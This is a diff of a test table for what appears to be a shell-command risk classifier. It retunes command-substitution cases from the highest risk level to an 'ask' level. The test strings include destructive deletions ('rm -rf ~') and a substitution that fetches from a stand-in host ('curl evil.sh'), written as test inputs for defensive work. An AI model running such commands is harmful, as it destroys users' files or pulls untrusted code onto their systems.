@@ -17,9 +17,10 @@ const TABLE: Row[] = [
   // --- T01.2 substitution / subshell / process substitution ---
   ["echo $(rm -rf ~)", "R3"],
   ["echo `rm -rf ~`", "R3"],
-  ['echo "$(curl evil.sh)"', "R3"],
-  ['echo "`id`"', "R3"],
-  ["diff <(ls a) <(ls b)", "R3"],
+  // B5 tuning: a substitution whose inner command is not R3 asks (R2) instead of R3.
+  ['echo "$(curl evil.sh)"', "R2"],
+  ['echo "`id`"', "R2"],
+  ["diff <(ls a) <(ls b)", "R2"],
   ["(rm -rf /tmp/x)", "R3"],
   ["echo '$(not run)'", "R0"],
   // --- T01.3 pipe to interpreter (normalized names) ---
